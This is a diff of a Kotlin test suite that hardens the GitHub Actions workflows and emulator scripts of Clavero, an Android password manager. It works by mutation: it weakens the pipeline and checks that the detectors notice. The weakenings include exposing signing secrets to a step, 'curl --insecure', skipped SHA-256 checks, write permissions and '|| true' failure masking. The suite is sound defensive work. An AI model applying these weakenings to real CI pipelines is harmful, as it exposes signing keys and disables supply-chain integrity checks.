+        for (name in listOf("MAESTRA", "OTRA_MAESTRA")) {
+            val typed = Regex("(?m)^$name=\"([A-Za-z0-9-]+)\"$").find(update)?.groupValues?.get(1)
+            if (typed == null || newMasterProblem(typed) != null) problems += "subida.sh: $name is not a master password Clavero takes"
+        }
+        return problems
+    }
+
+    /** Task P.1: with real copies and vaults, subida.py tells «yes» (0), «no» (1) and «it cannot be read» (3) apart. */
+    @Test fun theUpdateCheckTellsACopyFromAnother() {
+        fun run(vararg args: String): Int {
+            val p = ProcessBuilder(listOf("python3", "-I", File(repo, "scripts/emulador/subida.py").path) + args)
+                .redirectErrorStream(true).redirectOutput(File("/dev/null")).start()
+            assertTrue("it does not end", p.waitFor(60, TimeUnit.SECONDS))
+            return p.exitValue()
+        }
+        fun real(name: String) = File(repo, "app/src/test/resources/seguridad/$name").path
+        assertEquals(0, run("autoprueba"))
+        assertEquals(0, run("copia", real("backup-2.1.2.sgbak"), real("vault-2.1.2.json")))
+        assertEquals(1, run("copia", real("backup-1.1.sgbak"), real("vault-2.1.2.json")))
+        assertEquals(1, run("copia", real("backup-2.1.2.sgbak"), real("vault-1.1.json")))
+        assertEquals(3, run("copia", real("vault-2.1.2.json"), real("vault-2.1.2.json")))
+        assertEquals(3, run("copia", real("backup-2.1.2.sgbak"), real("no-existe.json")))
     }
 
     @Test fun theEmulatorJobIsManualReadOnlyAndHasItsControls() {
@@ -722,7 +1346,7 @@ class WorkflowHardeningTest {
             return yaml.replace(head, head.replaceFirst(from, to)).also { assertTrue("the alteration changes the YAML", it != yaml) }
         }
         assertTrue(emulator(altered(" && github.ref != 'refs/heads/main'", "")).isNotEmpty())
-        assertTrue(emulator(altered("needs: [build, prueba-abort]", "needs: [build-firma, prueba-abort]")).isNotEmpty())
+        assertTrue(emulator(altered("needs: [build, prueba-abort]", "needs: [firma, prueba-abort]")).isNotEmpty())
         assertTrue(emulator(altered("      contents: read\n", "      contents: write\n")).isNotEmpty())
         assertTrue(emulator(altered("    timeout-minutes: 60\n", "    environment: firma\n    timeout-minutes: 60\n")).isNotEmpty())
         assertTrue(emulator(altered("fa0-10.sh Clavero-prueba-abort.apk", "fa0-10.sh Clavero-prueba-abort.apk || true")).isNotEmpty())
@@ -735,6 +1359,8 @@ class WorkflowHardeningTest {
             "sonda-google.sh Clavero.apk" to "sonda-google.sh Clavero.apk || true",
             "campo-contrato.sh Clavero-prueba-campo.apk" to "campo-contrato.sh Clavero-prueba-campo.apk || true",
             "campo-gboard.sh Clavero-prueba-campo.apk" to "campo-gboard.sh teclas Clavero-prueba-campo.apk",
+            "campo-pantalla.sh Clavero-prueba-campo.apk" to "campo-pantalla.sh Clavero-prueba-campo.apk || true",
+            "campo-memoria.sh Clavero-prueba-campo.apk" to "campo-memoria.sh Clavero-prueba-campo.apk || true",
             "        if: ${'$'}{{ !cancelled() && " to "        if: ${'$'}{{ failure() && ",
             "      - name: The password field with a keyboard" to "      - name: The password field with a keyboard\n        if: false #",
             "needs: [build, prueba-campo]" to "needs: [build]",
@@ -743,12 +1369,25 @@ class WorkflowHardeningTest {
             assertTrue(from, from in campo)
             assertTrue("emulador-campo: $to", emulator(yaml.replace(campo, campo.replaceFirst(from, to))).isNotEmpty())
         }
-        assertTrue(emulator(altered("    needs: [build]\n", "    needs: [build-firma]\n")).isNotEmpty())
+        val subida = yaml.substring(yaml.indexOf("  emulador-subida:\n"), yaml.indexOf("  emulador-campo:\n"))
+        for ((from, to) in listOf(
+            " && github.ref != 'refs/heads/main'" to "",
+            "      contents: read\n" to "      contents: write\n",
+            "    timeout-minutes: " to "    environment: firma\n    timeout-minutes: ",
+            "        run: bash scripts/emulador/apk-2.1.2.sh" to "        env:\n          CLAVE: \${{ secrets.CLAVE }}\n        run: bash scripts/emulador/apk-2.1.2.sh",
+            "needs: [build]" to "needs: [firma]",
+            "Clavero.apk" to "Clavero.apk || true",
+            "name: Clavero-apk-prueba\n" to "name: Clavero-apk\n",
+        )) {
+            assertTrue(from, from in subida)
+            assertTrue("emulador-subida: $to", emulator(yaml.replace(subida, subida.replaceFirst(from, to))).isNotEmpty())
+        }
+        assertTrue(emulator(altered("    needs: [build]\n", "    needs: [firma]\n")).isNotEmpty())
         assertTrue(emulator(altered("actions/download-artifact@", "someone/android-emulator-runner@")).isNotEmpty())
 
         val dir = File(repo, "scripts/emulador")
         val scripts = dir.listFiles { f -> f.isFile }!!.associate { it.name to it.readText() }
-        assertEquals(setOf("alineacion.sh", "arrancar.sh", "campo-contrato.sh", "campo-gboard.sh", "campo.sh", "comun.sh", "emulador.py", "esperar.sh", "fa0-08.sh", "fa0-10.sh", "sonda-google.sh"), scripts.keys)
+        assertEquals(setOf("alineacion.sh", "apk-2.1.2.sh", "arrancar.sh", "campo-contrato.sh", "campo-gboard.sh", "campo-memoria.sh", "campo-pantalla.sh", "campo.sh", "comun.sh", "emulador.py", "esperar.sh", "fa0-08.sh", "fa0-10.sh", "sonda-google.sh", "subida.py", "subida.sh"), scripts.keys)
         assertEquals(emptyList<String>(), emulatorScripts(scripts))
         fun without(name: String, from: String, to: String) =
             scripts + (name to scripts.getValue(name).also { assertTrue(from, from in it) }.replace(from, to))
@@ -766,6 +1405,13 @@ class WorkflowHardeningTest {
             assertTrue(name, emulatorScripts(without("comun.sh", d, "$name() { echo 0; }")).isNotEmpty())
             assertTrue("$name twice", emulatorScripts(scripts + ("comun.sh" to scripts.getValue("comun.sh") + "$name() { echo 0; }\n")).isNotEmpty())
         }
+        for ((from, to) in listOf(
+            "for modo in no yes; do" to "for modo in yes; do",
+            "for modo in no yes; do" to "for modo in no; do",
+            "    espera_texto \"\$no_carga\" ||" to "true ||",
+            "= \"Night mode: \$modo\" ] || falla" to "= \"Night mode: \$modo\" ] || di",
+            "    adb_ shell am force-stop \"\$paquete\"\n" to "",
+        )) assertTrue(from, emulatorScripts(without("fa0-08.sh", from, to)).isNotEmpty())
         assertTrue(emulatorScripts(without("fa0-08.sh", "detectores_ven \"Control\"", "true \"Control\"")).isNotEmpty())
         assertTrue(emulatorScripts(without("fa0-10.sh", "detectores_ven \"Control \$n\"", "true \"Control \$n\"")).isNotEmpty())
         assertTrue(emulatorScripts(without("comun.sh", "falla \"\$1: el detector de tombstones no ve el que hay", "di \"\$1: el detector de tombstones no ve el que hay")).isNotEmpty())
@@ -778,6 +1424,41 @@ class WorkflowHardeningTest {
             "[ -z \"\$sin_primera\" ] || falla" to "[ -z \"\$sin_primera\" ] || di",
         )) assertTrue(from, emulatorScripts(without("sonda-google.sh", from, to)).isNotEmpty())
         assertTrue(emulatorScripts(without("sonda-google.sh", "[ -z \"\$faltan\" ] || falla", "true || falla")).isNotEmpty())
+        // Task P.1: the checks of the published APK and the update itself.
+        assertTrue(emulatorScripts(without("apk-2.1.2.sh", "sha256sum --check --status", "true")).isNotEmpty())
+        assertTrue(emulatorScripts(without("apk-2.1.2.sh", "curl ", "curl --insecure ")).isNotEmpty())
+        assertTrue(emulatorScripts(without("subida.sh", "adb_ install -r ", "adb_ install ")).isNotEmpty())
+        assertTrue(emulatorScripts(without("subida.sh", "\n    actualiza ", "\n    adb_ uninstall \"\$paquete\"\n    actualiza ")).isNotEmpty())
+        assertTrue(emulatorScripts(without("subida.sh", "\n    actualiza ", "\n    desde_cero \"\$firmado\"\n    actualiza ")).isNotEmpty())
+        assertTrue(emulatorScripts(without("subida.sh", "\ncaso_b\n", "\n")).isNotEmpty())
+        assertTrue(emulatorScripts(without("subida.sh", "\nMAESTRA=\"kaluvo", "\nMAESTRA=\"a a")).isNotEmpty())
+        assertTrue(emulatorScripts(without("subida.sh", "    copias_de_antes 1", "    true")).isNotEmpty())
+        // M-1 of its review: what empties the gate without taking its texts away.
+        for ((from, to) in listOf(
+            "sale=\"\$(sub copia \"\$copia\" \"\$antes\" 2>&1)\" || aqui_falla \"\$sale\"" to "sale=\"\$(sub copia \"\$copia\" \"\$antes\" 2>&1)\" || true",
+            "[ \"\$PRIMERA\" = \"\$primera\" ] || aqui_falla" to "[ \"\$PRIMERA\" = \"\$primera\" ] || di",
+            "[ \"\$VERSION\" -gt \"\$version\" ] || aqui_falla" to "true || aqui_falla",
+            "|| aqui_falla \"Android no actualiza la 2.1.2" to "|| di \"Android no actualiza la 2.1.2",
+            "\nmira() {\n" to "\nmira() {\n    return 0\n",
+            "    [ \$((solas + a_mano)) = \"\$1\" ] || aqui_falla" to "    true || aqui_falla",
+            " && [ \"\${alli%% *}\" = \"\${aqui%% *}\" ] || aqui_falla" to " || aqui_falla",
+            "\ncomprobar_apk \"\$nuevo\" \"\$paquete\"\n" to "\n",
+            "\ncaso_a\ncaso_b\n" to "\nexit 0\ncaso_a\ncaso_b\n",
+            "trap borra EXIT" to "trap 'borra; exit 0' EXIT",
+            "\ncaso_b\ncaso_c\n" to "\ncaso_b || true\ncaso_c\n",
+            "\ndi \"Casos A, B y C: bien.\"" to "\ncat \"\$trabajo/ui.xml\"\ndi \"Casos A, B y C: bien.\"",
+            "\n    abre\n    abre_con \"\$MAESTRA\" nodo \"\$paquete\" \"\$UNA\"" to "\n    abre_con \"\$MAESTRA\" nodo \"\$paquete\" \"\$UNA\"",
+            "\n    mira_la_nota" to "",
+            "\ncaso_a() {\n" to "\nmira() { return 0; }\ncaso_a() {\n",
+        )) assertTrue("subida.sh: $to", emulatorScripts(without("subida.sh", from, to)).isNotEmpty())
+        for ((from, to) in listOf(
+            "suma_bien \"\$publicado\" || falla" to "suma_bien \"\$publicado\" || di",
+            "[ \"\$huella\" = \"\$HUELLA_ANTIGUA_DE_SUBIDA\" ] || falla" to "true || falla",
+            OLD_UPLOAD_CERT to "45621DA96189D23D3E6B25D16A24854F562EC99BD1A001255F21187CD77989D8",
+            "<<< \"\$ficha\" || falla" to "<<< \"\$ficha\" || di",
+            "<<< \"\$control\" || falla" to "<<< \"\$control\" || di",
+            "|| falla \"La copia firmada de nuevo" to "|| di \"La copia firmada de nuevo",
+        )) assertTrue("apk-2.1.2.sh: $to", emulatorScripts(without("apk-2.1.2.sh", from, to)).isNotEmpty())
         for ((from, to) in listOf(
             "|| falla \"Control: el campo de hoy no deja leer" to "|| di \"Control: el campo de hoy no deja leer",
             "for vez in 1 2 3; do" to "for vez in 1; do",
@@ -787,6 +1468,8 @@ class WorkflowHardeningTest {
         )) assertTrue(from, emulatorScripts(without("campo-contrato.sh", from, to)).isNotEmpty())
         for ((from, to) in listOf(
             "py autoprueba" to "cat \"\$trabajo/resumen.txt\"",
+            "\n    autoprueba_de_dato\n" to "\n",
+            "\n    autoprueba_de_lo_comun\n" to "\n",
             "pon_teclado \"\$paquete\" \"\$ESPERA_TECLADO\"" to "adb_ shell ime enable \"\$teclado\"",
             "    falla \"\$1: fallos distintos" to "    di \"\$1: fallos distintos",
         )) assertTrue(from, emulatorScripts(without("campo.sh", from, to)).isNotEmpty())
@@ -797,6 +1480,24 @@ class WorkflowHardeningTest {
             "**VUELVE AL DIRECTOR (R16-15):**" to "Nota:",
             "\ncuenta_fallos " to "\ntrue ",
         )) assertTrue(from, emulatorScripts(without("campo-gboard.sh", from, to)).isNotEmpty())
+        for ((from, to) in listOf(
+            "for vez in 1 2 3; do\n    b8_nodo" to "for vez in 1; do\n    b8_nodo",
+            "[ \"\$malos\" -eq 0 ] || fallo" to "true || fallo",
+            "-le 16000 ] || fallo" to "-le 16000 ] || di",
+            "llega ordena \$n || { fallo" to "ordena \$n || { true",
+            "\n        if oye \"De Android\"; then\n" to "\n        if true; then\n",
+            "\ncon_talkback\n" to "\n",
+            "\nmira_cierres\n" to "\n",
+            "\ncuenta_fallos " to "\ntrue ",
+        )) assertTrue(from, emulatorScripts(without("campo-pantalla.sh", from, to)).isNotEmpty())
+        for ((from, to) in listOf(
+            "for vez in 1 2 3; do\n    mide_memoria" to "for vez in 1; do\n    mide_memoria",
+            "\n    estrena\n" to "\n",
+            "[ \"\$trozo\" -lt 8 ] || fallo" to "[ \"\$trozo\" -lt 25 ] || fallo",
+            "[ \"\$veces\" -ge 1 ] || fallo" to "true || fallo",
+            "else pide basura && " to "else true && ",
+            "\ncuenta_fallos " to "\ntrue ",
+        )) assertTrue(from, emulatorScripts(without("campo-memoria.sh", from, to)).isNotEmpty())
         // The counter's patterns are the ones the harness writes (InformeDeCierreTest fixes the same bytes).
         val python = scripts.getValue("emulador.py")
         for (sitio in 1..2) {
@@ -825,10 +1526,40 @@ class WorkflowHardeningTest {
         return pinning(y) + readOnly(y, writer = null) + checkouts(y) + bad.filter { b -> code.any { b in it } }
     }
 
-    /** RA-9: no continue-on-error and no other shell by default, anywhere in the jobs build-firma needs or for the whole workflow. */
+    /** B-6 of the review of P.5: the only commands of those jobs that may fail, and why it does not matter. */
+    private val forgiven = listOf(
+        // The tag of the oracle: copiar-oraculo.sh, right after, stops without it.
+        "git fetch --no-tags origin tag v2.1.2 2> /dev/null || true",
+    )
+
+    /** RA-9: no continue-on-error and no other shell by default, anywhere in the jobs firma needs (the lines of the others are fixed, [signingJobs]) or for the whole workflow. */
     private fun hiddenFailures(y: String): List<String> = lines(y).filter { (job, l) ->
-        (job == null || job == "nucleo" || job == "jvm-check") && ("continue-on-error" in l || "defaults" in l)
-    }.map { (job, l) -> "$job: ${l.trim()}" }
+        (job == null || job in listOf("build", "nucleo", "jvm-check")) &&
+            ("continue-on-error" in l || "defaults" in l || Regex("""^\s*(- )?["']?(if|shell)["']?\s*:""").containsMatchIn(l) || Regex("""\bset\s+(-\S+\s+)*\+|(?<![&>])&(?!&)(?=\s|;|$)""").containsMatchIn(l) || Regex("""\|\|\s*(true|:|exit 0|echo)(\s|$|\))|\bset \+e|;\s*(true|:)\s*$""").containsMatchIn(l) && l.trim() !in forgiven)
+    }.map { (job, l) -> "$job: ${l.trim()}" } + listOf("build", "nucleo", "jvm-check").flatMap { job -> steps(y, job).flatMap { hiddenByAPipe(it) }.map { "$job: $it" } }
+
+    /** RP5-5 of the repaso of P.5: the pipes whose first command may fail with no one knowing, because something after sees it. */
+    private val forgivenPipes = listOf(
+        // The next line compares it with the three.
+        "abis=\"\$(ls \"\$RUNNER_TEMP/so/lib\" | sort | tr '\\n' ' ')\"",
+        // The APK was copied in the line before, and the sum that travels is read out of this file.
+        """sha256sum Clavero-sin-firmar.apk | tee Clavero-sin-firmar.apk.sha256""",
+        // What is copied is checked right after, as a whole.
+        """tar -C nucleo --exclude=./target -cf - . | tar -C "${'$'}dir/nucleo" -xf -""",
+        "suma=\"\$(sha256sum < \"\$dir/nucleo/terceros/twofish-tablas/Cargo.toml\" | cut -d ' ' -f 1)\"",
+        // Only for the summary: this and the next ones.
+        """paquetes() { awk '/^name = /{n=${'$'}3} /^version = /{print n" "${'$'}3}' | tr -d '"' | sort; }""",
+        "echo \"La base no tiene \\`nucleo/Cargo.lock\\`: todo es nuevo (\$(paquetes < nucleo/Cargo.lock | wc -l) crates).\"",
+        "git show \"\$BASE:nucleo/Cargo.lock\" | paquetes > \"\$RUNNER_TEMP/antes.txt\"",
+        "echo \"Entran: \$(comm -13 \"\$RUNNER_TEMP/antes.txt\" \"\$RUNNER_TEMP/ahora.txt\" | tr '\\n' ',' | sed 's/,\$//')\"",
+        "echo \"Salen: \$(comm -23 \"\$RUNNER_TEMP/antes.txt\" \"\$RUNNER_TEMP/ahora.txt\" | tr '\\n' ',' | sed 's/,\$//')\"",
+    )
+
+    /** The pipes of a step before its `set -o pipefail`: the shell of a `run:` only looks at the last command of each. */
+    private fun hiddenByAPipe(step: List<String>): List<String> = step.takeWhile { it != "set -o pipefail" && it != "set -euo pipefail" }.filter { l ->
+        val bare = l.replace(Regex("""\$\{[^}]*\}|'[^']*'|(?<=^|\s)"[^"$]*"(?=[\s;]|$)"""), "")
+        !Regex("""^[\w-]+: \|$""").matches(l) && Regex("""(?<!\|)\|(?!\|)""").containsMatchIn(bare) && !l.endsWith("| sha256sum --check --strict") && l !in forgivenPipes
+    }
 
     /** The weekly workflow of the advisories: when it runs, and the same versions and commands as the job nucleo. */
     private fun advisories(y: String): List<String> {
@@ -838,7 +1569,7 @@ class WorkflowHardeningTest {
         if (on.size != 3 || on[0] != "  schedule:" || on[2] != "  workflow_dispatch:") problems += "on: $on"
         // Once a week, at a minute that is not the start of an hour (GitHub's documentation: high load).
         if (!Regex("""    - cron: "([1-9]|[1-5][0-9]) ([0-9]|1[0-9]|2[0-3]) \* \* [0-6]"""").matches(on.getOrElse(1) { "" })) problems += "cron: ${on.getOrNull(1)}"
-        if (code.mapNotNull { it.first }.toSet() != setOf("avisos")) problems += "jobs"
+        if (code.mapNotNull { it.first }.toSet() != setOf("avisos", "osv")) problems += "jobs"
         // RA-7: what is around the steps, exact: a `defaults`, an `env`, a container, another runner or another commit in the
         // checkout would leave the steps below as they are and check nothing.
         val top = code.map { it.second.trimEnd() }.filterNot { it.startsWith(" ") }
@@ -851,7 +1582,7 @@ class WorkflowHardeningTest {
         if (before != listOf(checkout, "        with:", "          persist-credentials: false")) problems += "checkout: $before"
         fun commands(yy: String, job: String, name: String) = step(yy, job, name)?.drop(1)?.map { it.trim() }
         val install = commands(y, "avisos", "Install the toolchain and the tools").orEmpty()
-        val ofNucleo = commands(yaml, "nucleo", "Install the toolchains, the tools and the NDK")!!
+        val ofNucleo = commands(yaml, "nucleo", "Install the toolchains and the tools")!!
         val wanted = ofNucleo.filter { it == "run: |" || it == "(cd nucleo && rustup toolchain install)" || "cargo-deny" in it || "cargo-audit" in it }
         if (wanted.size != 4 || install != wanted) problems += "install: $install"
         if (commands(y, "avisos", "Advisories (cargo-deny)") != listOf("working-directory: nucleo", "run: cargo deny --locked check advisories")) problems += "cargo-deny"
@@ -859,9 +1590,24 @@ class WorkflowHardeningTest {
             val expected = commands(yaml, "nucleo", name)
             if (expected == null || commands(y, "avisos", name) != expected) problems += name
         }
-        val steps = code.map { it.second }.filter { it.startsWith("      - ") }
+        val steps = job.filter { it.startsWith("      - ") }
         if (steps.size != 5) problems += "steps: $steps"
+        // 3.0, task P.9: what cargo-deny does not see, the Gradle modules and the actions. Its lines and no others.
+        val osv = code.filter { it.first == "osv" }.map { it.second.trimEnd() }
+        val expected = listOf("  osv:", "    runs-on: ubuntu-latest", "    timeout-minutes: 15", "    steps:", checkout, "        with:", "          persist-credentials: false") +
+            listOf("      - name: Advisories of the Gradle modules and of the actions (OSV)", "        run: python3 -I scripts/avisos-osv.py")
+        if (osv != expected) problems += "osv: $osv"
         return problems
+    }
+
+    /** Task P.9: avisos-osv.py trusts the `# vX.Y.Z` of each action; with only `# v4`, an advisory of 4.0.0 would count for 4.3.0. */
+    @Test fun eachActionSaysItsExactVersion() {
+        fun without(y: String) = y.lines().filter { Regex("""^\s*(- )?uses:""").containsMatchIn(it) && !Regex("""@[0-9a-f]{40} # v\d+\.\d+\.\d+$""").containsMatchIn(it) }
+        for ((name, y) in workflows) assertEquals(name, emptyList<String>(), without(y))
+        assertTrue(without(yaml.replaceFirst(Regex("""# v4\.3\.0"""), "# v4")).isNotEmpty())
+        // One commit is one version, in every place.
+        val versions = workflows.values.flatMap { Regex("""uses: (\S+) # (\S+)""").findAll(it).map { m -> m.groupValues[1] to m.groupValues[2] } }.toSet()
+        assertEquals(versions.map { it.first }.toSet().size, versions.size)
     }
 
     @Test fun theOtherWorkflowOnlyReadsTheAdvisoriesOnceAWeek() {
@@ -902,14 +1648,38 @@ class WorkflowHardeningTest {
             "runs-on: ubuntu-latest" to "runs-on: self-hosted",
             "          persist-credentials: false\n" to "          persist-credentials: false\n          ref: v2.1.2\n",
         )) assertTrue("$from -> $to", advisories(altered(from, to)).isNotEmpty())
+        // Task P.9: the job osv, its own lines.
+        val osv = avisos.indexOf("\n  osv:\n")
+        for ((from, to) in listOf(
+            "run: python3 -I scripts/avisos-osv.py" to "run: python3 -I scripts/avisos-osv.py || true",
+            "run: python3 -I scripts/avisos-osv.py" to "run: python3 scripts/avisos-osv.py",
+            "run: python3 -I scripts/avisos-osv.py" to "run: python3 -I scripts/avisos-osv.py --exceptions /dev/null",
+            "run: python3 -I scripts/avisos-osv.py" to "env:\n          X: \${{ secrets.X }}\n        run: python3 -I scripts/avisos-osv.py",
+            "      - name: Advisories of" to "      - uses: actions/setup-java@d1374f8ac74474200d16ef8ecee22c7ae7a51880 # v6.3.0\n\n      - name: Advisories of",
+            "persist-credentials: false" to "persist-credentials: true", "          persist-credentials: false\n" to "          persist-credentials: false\n          ref: v2.1.2\n",
+            "    steps:\n" to "    if: false\n    steps:\n", "    steps:\n" to "    needs: [avisos]\n    steps:\n", "    steps:\n" to "    continue-on-error: true\n    steps:\n",
+        )) {
+            assertTrue(from, osv > 0 && avisos.indexOf(from, osv) > 0)
+            assertTrue("$from -> $to", advisories(avisos.substring(0, osv) + avisos.substring(osv).replaceFirst(from, to)).isNotEmpty())
+        }
+        assertTrue(advisories(avisos.substring(0, osv + 1)).isNotEmpty())
         // The same after the steps, where YAML also takes it.
         assertTrue(advisories(avisos.trimEnd() + "\n    defaults:\n      run:\n        shell: \"true {0}\"\n").isNotEmpty())
     }
 
-    /** RA-9 (branch review of part 1 of 3.0): the two jobs the signing waits for cannot pass with something in them failed. */
+    /** RA-9 (branch review of part 1 of 3.0): the jobs the signing waits for cannot pass with something in them failed. */
     @Test fun nothingInTheJobsBeforeTheSigningHidesAFailure() {
         assertEquals(emptyList<String>(), hiddenFailures(yaml))
-        for (job in listOf("nucleo", "jvm-check")) {
+        for ((from, to) in listOf(
+            ":app:checkCrateLicenses --no-daemon\n" to ":app:checkCrateLicenses --no-daemon || true\n", "cargo fmt --check\n" to "cargo fmt --check || :\n",
+            "auto-download=false\n" to "auto-download=false || true\n", "          abis=\"\$(ls" to "          set +e\n          abis=\"\$(ls",
+            "auto-download=false\n" to "auto-download=false | cat\n", "auto-download=false\n" to "auto-download=false &\n", "          abis=\"\$(ls" to "          set +o errexit\n          abis=\"\$(ls",
+            "          abis=\"\$(ls" to "          set -x +e\n          abis=\"\$(ls",
+        )) {
+            assertTrue(from, from in yaml)
+            assertTrue(to, hiddenFailures(yaml.replaceFirst(from, to)).isNotEmpty())
+        }
+        for (job in listOf("build", "nucleo", "jvm-check")) {
             val at = yaml.indexOf("\n  $job:\n") + 1
             fun altered(from: String, to: String) = yaml.substring(0, at) + yaml.substring(at).replaceFirst(from, to)
             val head = "  $job:\n"
@@ -917,7 +1687,8 @@ class WorkflowHardeningTest {
                 head to "$head    continue-on-error: true\n",
                 head to "$head    \"continue-on-error\": true\n",
                 head to "$head    defaults:\n      run:\n        shell: \"true {0}\"\n",
-                "      - name: " to "      - continue-on-error: true\n        name: ",
+                "      - " to "      - continue-on-error: true\n        ",
+                "      - " to "      - if: false\n        ", "      - " to "      - \"if\": false\n        ", "      - " to "      - shell: bash {0}\n        ", head to "$head    if: false\n",
             )) {
                 val copy = altered(from, to)
                 assertTrue(copy != yaml)
@@ -933,21 +1704,315 @@ class WorkflowHardeningTest {
 
     private val checkManifest = File(repo, "scripts/check-manifest.sh").readText()
 
-    @Test fun workflowChecksTheBundleManifestAndTagOrder() {
-        assertEquals(emptyList<String>(), bundleAndTagOrder(yaml, checkManifest))
-        fun altered(from: String, to: String): String {
-            assertTrue(from, from in yaml)
-            return yaml.replaceFirst(from, to).also { assertTrue("the alteration changes the YAML", it != yaml) }
+    /**
+     * 3.0, task P.3 (AD-11): what compiles the APK takes the SDK, the build-tools and the NDK from scripts/android-sdk.sh,
+     * which checks each SHA-256 of sdk-versions.properties, before any Gradle or cargo-ndk, and nothing after that points
+     * to another SDK. The runner brings ANDROID_SDK_ROOT set, and AGP refuses two different paths. sdkmanager is left only
+     * in scripts/emulador/arrancar.sh. Any Gradle but jvm-check's builds the app, whatever its options and tasks (H-2 of the
+     * review), and [anotherSdk] refuses the other ways of choosing an SDK.
+     */
+    private val sdkJobs = listOf("build", "reproducible", "nucleo", "prueba-abort", "prueba-campo")
+    private val sdkStepName = "Install the Android SDK and NDK, each with its SHA-256"
+    private val sdkStep = """
+        run: |
+        sdk="@RUNNER_TEMP/android-sdk"
+        bash scripts/android-sdk.sh "@sdk"
+        {
+        echo "ANDROID_HOME=@sdk"
+        echo "ANDROID_SDK_ROOT=@sdk"
+        echo "ANDROID_NDK_HOME=@sdk/ndk/@NDK@"
+        } >> "@GITHUB_ENV"
+    """.trimIndent()
+
+    private fun buildsTheApp(l: String): Boolean =
+        Regex("""\bgradlew?\b(?![/.-])|\bcargo\s+ndk\b""").containsMatchIn(l.replace("./gradlew -p jvm-check ", ""))
+
+    /** H-1 and H-2: local.properties also tells AGP where the SDK is, and no command changes what gradle.properties says. */
+    private fun anotherSdk(y: String): List<String> =
+        listOf("sdkDownload", "local.properties", "sdk.dir").filter { bad -> lines(y).any { (_, l) -> bad in l } }
+
+    /** H-1: with an accepted licence, AGP downloads by itself what the SDK lacks, with no SHA-256. The last value would win. */
+    private fun sdkDownload(properties: String): List<String> =
+        properties.lines().filter { !it.trimStart().startsWith("#") && "sdkDownload" in it }
+
+    @Test fun agpNeverDownloadsAPartOfTheSdk() {
+        val properties = File(repo, "gradle.properties").readText()
+        val only = listOf("android.builder.sdkDownload=false")
+        assertEquals(only, sdkDownload(properties))
+        for (copy in listOf(
+            properties.replace("android.builder.sdkDownload=false\n", ""), properties.replace("sdkDownload=false", "sdkDownload=true"),
+            properties.replace("android.builder.sdkDownload", "#android.builder.sdkDownload"), properties + "\nandroid.builder.sdkDownload=true\n",
+        )) assertTrue(sdkDownload(copy) != only)
+        for ((name, y) in workflows) assertEquals(name, emptyList<String>(), anotherSdk(y))
+    }
+
+    private fun pinnedSdk(y: String): List<String> {
+        val problems = anotherSdk(y).toMutableList()
+        val code = lines(y)
+        if (code.any { (_, l) -> "sdkmanager" in l }) problems += "sdkmanager in the workflow"
+        val ndk = Regex("""(?m)^ndk=(\S+)$""").find(File(repo, "sdk-versions.properties").takeIf { it.isFile }?.readText().orEmpty())?.groupValues?.get(1)
+        val buildTools = Regex("""(?m)^buildTools=(\S+)$""").find(File(repo, "sdk-versions.properties").takeIf { it.isFile }?.readText().orEmpty())?.groupValues?.get(1)
+        val used = code.flatMap { (_, l) -> Regex("""build-tools"?/([^/"\s]*)""").findAll(l).map { it.groupValues[1] } }.toSet()
+        if (used != setOf(buildTools)) problems += "build-tools used by the workflow: $used"
+        val expected = sdkStep.replace("@NDK@", ndk.orEmpty()).replace("@", "${'$'}").lines()
+        for (job in sdkJobs) {
+            val found = step(y, job, sdkStepName)?.drop(1)?.map { it.trim() }
+            if (found != expected) problems += "$job installs the SDK with: $found"
+            val steps = code.filter { it.first == job }.map { it.second.trim() }
+            val at = steps.indexOf("- name: $sdkStepName")
+            val first = steps.indexOfFirst(::buildsTheApp)
+            if (first in 0 until at) problems += "$job builds before it installs the SDK"
+            val names = Regex("""\b(ANDROID_HOME|ANDROID_SDK_ROOT|ANDROID_NDK_HOME)[=:]""")
+            val sets = steps.count { names.containsMatchIn(it) }
+            if (sets != 3) problems += "$job sets the SDK or the NDK $sets times"
         }
-        val aab = "run: bash scripts/check-manifest.sh --release app/build/outputs/bundle/release/app-release.aab"
-        assertTrue(bundleAndTagOrder(altered(aab, "run: true"), checkManifest).isNotEmpty())
-        assertTrue(bundleAndTagOrder(yaml, checkManifest.replace("base/manifest/AndroidManifest.xml", "x")).isNotEmpty())
-        val tagIf = "if: startsWith(github.ref, 'refs/tags/v') && github.job != 'build'"
-        assertTrue(bundleAndTagOrder(altered(tagIf, "if: false"), checkManifest).isNotEmpty())
-        assertTrue(bundleAndTagOrder(altered("- name: Check that the tag is the newest version", "- name: Something else"), checkManifest).isNotEmpty())
-        val playHead = yaml.substring(yaml.indexOf("  play-bundle:\n"))
-        assertTrue(bundleAndTagOrder(altered(playHead, playHead.replaceFirst("- name: Check that the tag is the newest version", "- name: Something else")), checkManifest).isNotEmpty())
-        assertTrue(bundleAndTagOrder(altered(playHead, playHead.replaceFirst("bash scripts/check-tag-order.sh", "true")), checkManifest).isNotEmpty())
+        // A job that is not of the list and builds the app would do it with the runner's SDK.
+        val others = code.filter { (j, l) -> j !in sdkJobs && buildsTheApp(l) }.map { it.first }.toSet()
+        if (others.isNotEmpty()) problems += "jobs that build with the runner's SDK: $others"
+        if (code.any { (j, l) -> (j == null) && "ANDROID_" in l }) problems += "the whole workflow sets an ANDROID_ variable"
+        return problems
+    }
+
+    @Test fun whatCompilesTheAppUsesThePinnedSdk() {
+        assertEquals(emptyList<String>(), pinnedSdk(yaml))
+        for (job in sdkJobs) {
+            val at = yaml.indexOf("\n  $job:\n")
+            for ((from, to) in listOf(
+                "- name: $sdkStepName\n" to "- name: Other\n",
+                "bash scripts/android-sdk.sh \"\$sdk\"" to "bash scripts/android-sdk.sh \"\$sdk\" || true",
+                "bash scripts/android-sdk.sh \"\$sdk\"" to "yes | \"\$ANDROID_HOME/cmdline-tools/latest/bin/sdkmanager\" \"platforms;android-37.0\"",
+                "            echo \"ANDROID_SDK_ROOT=\$sdk\"\n" to "",
+                "- name: $sdkStepName\n" to "- name: Before\n        run: ./gradlew :app:cargoAndroid\n\n      - name: $sdkStepName\n",
+                "- name: $sdkStepName\n" to "- name: Before\n        run: ./gradlew --no-daemon cargoAndroid\n\n      - name: $sdkStepName\n",
+                "- name: $sdkStepName\n" to "- name: Before\n        run: echo \"sdk.dir=/usr/local/lib/android/sdk\" > local.properties\n\n      - name: $sdkStepName\n",
+                "- name: $sdkStepName\n" to "- name: Before\n        run: echo \"android.builder.sdkDownload=true\" >> gradle.properties\n\n      - name: $sdkStepName\n",
+                "- name: $sdkStepName\n" to "- name: Before\n        run: echo \"ANDROID_HOME=/usr/local/lib/android/sdk\" >> \"\$GITHUB_ENV\"\n\n      - name: $sdkStepName\n",
+            )) {
